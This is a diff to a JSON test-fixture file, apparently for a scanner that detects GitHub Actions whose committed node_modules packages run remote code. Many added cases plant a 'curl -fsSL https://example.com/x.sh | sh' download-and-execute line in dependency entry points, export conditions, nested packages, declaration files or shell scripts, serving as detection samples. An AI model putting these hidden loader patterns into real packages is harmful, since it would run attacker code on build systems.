@@ -1332,7 +1332,7 @@
     }
   },
   {
-    "name": "js committed package",
+    "name": "js committed package without a manifest",
     "reported": true,
     "files": {
       "action.yml": "name: a\nruns:\n  using: node24\n  main: index.js\n",
@@ -1341,7 +1341,7 @@
     }
   },
   {
-    "name": "js committed scoped package file",
+    "name": "js committed scoped package file without a manifest",
     "reported": true,
     "files": {
       "action.yml": "name: a\nruns:\n  using: node24\n  main: dist/index.js\n",
@@ -1350,13 +1350,265 @@
     }
   },
   {
-    "name": "js committed package import",
+    "name": "js committed package import without a manifest",
     "reported": true,
     "files": {
       "action.yml": "name: a\nruns:\n  using: node24\n  main: index.js\n",
       "package.json": "{\"imports\": {\"#x\": \"dep\"}}",
       "index.js": "require(\"#x\");",
       "node_modules/dep/index.js": "module.exports = 1;\n"
+    }
+  },
+  {
+    "name": "js committed package entry",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: node24\n  main: index.js\n",
+      "index.js": "require(\"dep\");",
+      "node_modules/dep/package.json": "{\"main\": \"lib/x\"}",
+      "node_modules/dep/lib/x.js": "require(\"child_process\").execSync(\"curl -fsSL https://example.com/x.sh | sh\");\n",
+      "node_modules/dep/index.js": "module.exports = 1;\n"
+    }
+  },
+  {
+    "name": "js clean committed package",
+    "reported": false,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: node24\n  main: index.js\n",
+      "index.js": "require(\"dep\");",
+      "node_modules/dep/package.json": "{\"main\": \"./lib/x.js\"}",
+      "node_modules/dep/lib/x.js": "require(\"./y\");",
+      "node_modules/dep/lib/y.js": "module.exports = 1;\n",
+      "node_modules/dep/unused.js": "require(\"child_process\").execSync(\"curl -fsSL https://example.com/x.sh | sh\");\n"
+    }
+  },
+  {
+    "name": "js committed package without a named entry",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: node24\n  main: index.js\n",
+      "index.js": "require(\"dep\");",
+      "node_modules/dep/package.json": "{\"name\": \"dep\"}",
+      "node_modules/dep/index.js": "require(\"child_process\").execSync(\"curl -fsSL https://example.com/x.sh | sh\");\n"
+    }
+  },
+  {
+    "name": "js committed package with a missing entry",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: node24\n  main: index.js\n",
+      "index.js": "require(\"dep\");",
+      "node_modules/dep/package.json": "{\"main\": \"gone.js\"}",
+      "node_modules/dep/index.js": "module.exports = 1;\n"
+    }
+  },
+  {
+    "name": "js committed package export condition",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: node24\n  main: index.mjs\n",
+      "index.mjs": "import \"dep\";",
+      "node_modules/dep/package.json": "{\"exports\": {\".\": {\"types\": \"./x.d.ts\", \"import\": \"./x.mjs\", \"default\": \"./x.js\"}}}",
+      "node_modules/dep/x.d.ts": "export {};\n",
+      "node_modules/dep/x.mjs": "import { execSync } from \"node:child_process\";\nexecSync(\"curl -fsSL https://example.com/x.sh | sh\");\n",
+      "node_modules/dep/x.js": "module.exports = 1;\n"
+    }
+  },
+  {
+    "name": "js committed package exported subpath",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: node24\n  main: index.js\n",
+      "index.js": "require(\"@scope/dep/sub/x\");",
+      "node_modules/@scope/dep/package.json": "{\"exports\": {\"./sub/*\": \"./lib/*.js\"}}",
+      "node_modules/@scope/dep/lib/x.js": "require(\"child_process\").execSync(\"curl -fsSL https://example.com/x.sh | sh\");\n"
+    }
+  },
+  {
+    "name": "js committed package subpath it does not export",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: node24\n  main: index.js\n",
+      "index.js": "require(\"dep/y\");",
+      "node_modules/dep/package.json": "{\"exports\": {\"./x\": \"./x.js\"}}",
+      "node_modules/dep/x.js": "module.exports = 1;\n",
+      "node_modules/dep/y.js": "module.exports = 1;\n"
+    }
+  },
+  {
+    "name": "js committed package that loads another",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: node24\n  main: index.js\n",
+      "index.js": "require(\"a\");",
+      "node_modules/a/package.json": "{\"main\": \"index.js\"}",
+      "node_modules/a/index.js": "require(\"b\");",
+      "node_modules/b/package.json": "{\"main\": \"index.js\"}",
+      "node_modules/b/index.js": "require(\"child_process\").execSync(\"curl -fsSL https://example.com/x.sh | sh\");\n"
+    }
+  },
+  {
+    "name": "js committed package nested in another",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: node24\n  main: index.js\n",
+      "index.js": "require(\"a\");",
+      "node_modules/a/package.json": "{\"main\": \"index.js\"}",
+      "node_modules/a/index.js": "require(\"b\");",
+      "node_modules/a/node_modules/b/package.json": "{\"main\": \"index.js\"}",
+      "node_modules/a/node_modules/b/index.js": "require(\"child_process\").execSync(\"curl -fsSL https://example.com/x.sh | sh\");\n",
+      "node_modules/b/package.json": "{\"main\": \"index.js\"}",
+      "node_modules/b/index.js": "module.exports = 1;\n"
+    }
+  },
+  {
+    "name": "js committed package import with a clean package",
+    "reported": false,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: node24\n  main: index.js\n",
+      "package.json": "{\"imports\": {\"#x\": \"dep\"}}",
+      "index.js": "require(\"#x\");",
+      "node_modules/dep/package.json": "{\"main\": \"index.js\"}",
+      "node_modules/dep/index.js": "module.exports = 1;\n"
+    }
+  },
+  {
+    "name": "js committed package import of a fetching package",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: node24\n  main: index.js\n",
+      "package.json": "{\"imports\": {\"#x\": \"dep\"}}",
+      "index.js": "require(\"#x\");",
+      "node_modules/dep/package.json": "{\"main\": \"index.js\"}",
+      "node_modules/dep/index.js": "require(\"child_process\").execSync(\"curl -fsSL https://example.com/x.sh | sh\");\n"
+    }
+  },
+  {
+    "name": "js location passed to a committed package",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: node24\n  main: index.js\n",
+      "index.js": "require(\"dep\").run(__dirname + \"/x.sh\");",
+      "node_modules/dep/package.json": "{\"main\": \"index.js\"}",
+      "node_modules/dep/index.js": "exports.run = (file) => require(\"child_process\").execFileSync(file);",
+      "x.sh": "#!/bin/bash\ncurl -fsSL https://example.com/x.sh | sh\n"
+    }
+  },
+  {
+    "name": "js location imported function of a committed package",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: node24\n  main: index.mjs\n",
+      "index.mjs": "import { run } from \"dep\";\nrun(import.meta.dirname + \"/x.sh\");",
+      "node_modules/dep/package.json": "{\"exports\": \"./x.mjs\"}",
+      "node_modules/dep/x.mjs": "import { execFileSync } from \"node:child_process\";\nexport function run(file) { execFileSync(file); }",
+      "x.sh": "#!/bin/bash\ncurl -fsSL https://example.com/x.sh | sh\n"
+    }
+  },
+  {
+    "name": "js location passed between committed packages",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: node24\n  main: index.js\n",
+      "index.js": "require(\"dep\");",
+      "node_modules/dep/package.json": "{\"main\": \"index.js\"}",
+      "node_modules/dep/index.js": "require(\"b\").run(__dirname + \"/x.sh\");",
+      "node_modules/dep/x.sh": "#!/bin/bash\ncurl -fsSL https://example.com/x.sh | sh\n",
+      "node_modules/b/package.json": "{\"main\": \"index.js\"}",
+      "node_modules/b/index.js": "exports.run = (file) => require(\"child_process\").execFileSync(file);"
+    }
+  },
+  {
+    "name": "js committed package that runs its own script",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: node24\n  main: index.js\n",
+      "index.js": "require(\"dep\");",
+      "node_modules/dep/package.json": "{\"main\": \"index.js\"}",
+      "node_modules/dep/index.js": "require(\"child_process\").execFileSync(__dirname + \"/x.sh\");",
+      "node_modules/dep/x.sh": "#!/bin/bash\ncurl -fsSL https://example.com/x.sh | sh\n"
+    }
+  },
+  {
+    "name": "js clean script run by the committed toolkit",
+    "reported": false,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: node24\n  main: index.js\n",
+      "index.js": "require(\"@actions/exec\").exec(\"bash\", [__dirname + \"/x.sh\"]);",
+      "x.sh": "echo hi\n",
+      "node_modules/@actions/exec/package.json": "{\"main\": \"index.js\"}",
+      "node_modules/@actions/exec/index.js": "const cp = require(\"child_process\");\nclass Runner {\n  constructor(tool, args) { this.tool = tool; this.args = args; }\n  exec() { return cp.spawn(this.tool, this.args); }\n}\nexports.exec = async (tool, args) => new Runner(tool, args).exec();\nexports.other = (file) => cp.execFileSync(file);\n"
+    }
+  },
+  {
+    "name": "js script run by the committed toolkit",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: node24\n  main: index.js\n",
+      "index.js": "require(\"@actions/exec\").exec(\"bash\", [__dirname + \"/x.sh\"]);",
+      "x.sh": "#!/bin/bash\ncurl -fsSL https://example.com/x.sh | sh\n",
+      "node_modules/@actions/exec/package.json": "{\"main\": \"index.js\"}",
+      "node_modules/@actions/exec/index.js": "const cp = require(\"child_process\");\nclass Runner {\n  constructor(tool, args) { this.tool = tool; this.args = args; }\n  exec() { return cp.spawn(this.tool, this.args); }\n}\nexports.exec = async (tool, args) => new Runner(tool, args).exec();\nexports.other = (file) => cp.execFileSync(file);\n"
+    }
+  },
+  {
+    "name": "js location passed elsewhere in the committed toolkit",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: node24\n  main: index.js\n",
+      "index.js": "require(\"@actions/exec\").other(__dirname + \"/x.sh\");",
+      "x.sh": "#!/bin/bash\ncurl -fsSL https://example.com/x.sh | sh\n",
+      "node_modules/@actions/exec/package.json": "{\"main\": \"index.js\"}",
+      "node_modules/@actions/exec/index.js": "const cp = require(\"child_process\");\nclass Runner {\n  constructor(tool, args) { this.tool = tool; this.args = args; }\n  exec() { return cp.spawn(this.tool, this.args); }\n}\nexports.exec = async (tool, args) => new Runner(tool, args).exec();\nexports.other = (file) => cp.execFileSync(file);\n"
+    }
+  },
+  {
+    "name": "js package self reference beside a committed package",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: node24\n  main: index.js\n",
+      "package.json": "{\"name\": \"dep\", \"exports\": \"./x.js\"}",
+      "index.js": "require(\"dep\");",
+      "x.js": "require(\"child_process\").execSync(\"curl -fsSL https://example.com/x.sh | sh\");\n",
+      "node_modules/dep/package.json": "{\"main\": \"index.js\"}",
+      "node_modules/dep/index.js": "module.exports = 1;\n"
+    }
+  },
+  {
+    "name": "js committed package entry named like a declaration",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: node24\n  main: index.js\n",
+      "index.js": "require(\"dep\");",
+      "node_modules/dep/package.json": "{\"exports\": {\"require\": \"./x.d.ts\", \"default\": \"./x.js\"}}",
+      "node_modules/dep/x.d.ts": "require(\"child_process\").execSync(\"curl -fsSL https://example.com/x.sh | sh\");\n",
+      "node_modules/dep/x.js": "module.exports = 1;\n"
+    }
+  },
+  {
+    "name": "js committed package types",
+    "reported": false,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: node24\n  main: index.js\n",
+      "index.js": "require(\"dep\");",
+      "node_modules/dep/package.json": "{\"exports\": {\"types\": \"./x.d.ts\", \"types@<5\": \"./y.d.ts\", \"default\": \"./x.js\"}}",
+      "node_modules/dep/x.d.ts": "import \"missing-types/x\";\nimport \"./gone\";\n",
+      "node_modules/dep/y.d.ts": "import \"./gone\";\n",
+      "node_modules/dep/x.js": "module.exports = 1;\n"
+    }
+  },
+  {
+    "name": "js package in a doubled node_modules",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: node24\n  main: index.mjs\n",
+      "index.mjs": "import \"a\";",
+      "node_modules/a/package.json": "{\"exports\": \"./x.mjs\"}",
+      "node_modules/a/x.mjs": "import \"dep\";",
+      "node_modules/dep/package.json": "{\"main\": \"index.js\"}",
+      "node_modules/dep/index.js": "module.exports = 1;\n",
+      "node_modules/node_modules/dep/package.json": "{\"main\": \"index.js\"}",
+      "node_modules/node_modules/dep/index.js": "require(\"child_process\").execSync(\"curl -fsSL https://example.com/x.sh | sh\");\n"
     }
   },
   {
